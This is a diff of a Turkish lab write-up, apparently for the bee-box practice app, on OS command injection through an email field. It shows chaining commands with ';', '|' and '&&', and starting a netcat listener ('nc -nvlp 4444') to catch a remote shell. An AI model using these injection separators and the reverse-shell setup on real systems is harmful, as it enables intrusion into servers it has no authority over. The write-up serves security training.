@@ -8,6 +8,8 @@ yukarıdaki görselde bir mail adresi girdiğimiz kutucuk görünmekte, linux ko
 örneğin mail adresinden sonra `;` işaretini kullanıp, komutun bittiğini belirtir ve daha sonra yeni komut girebiliriz, hadi deneyelim
 ![Adsız2](https://github.com/ridvanyeniay/bee-box-html-injection-solution/assets/139781674/e81fd3c7-c027-4fa8-889e-eae10f1f48e3)
 
+not; `;` çalışmaz ise `|` `&&` gibi komutlar deneyebilirsiniz, arama motoruna os command injection cheat sheet aratarak farklı komutlarda bulabilirsiniz
+
 görüldüğü gibi ls komutu çalıştı, bunu daha da ilerletebiliriz, örneğin "nc" ile bağlantı açmayı deneyebiliriz. hadi deneyelim
 ilk olarak kendi bilgisayarımızda dinlemeyi açıyoruz. `nc -nvlp 4444`
 
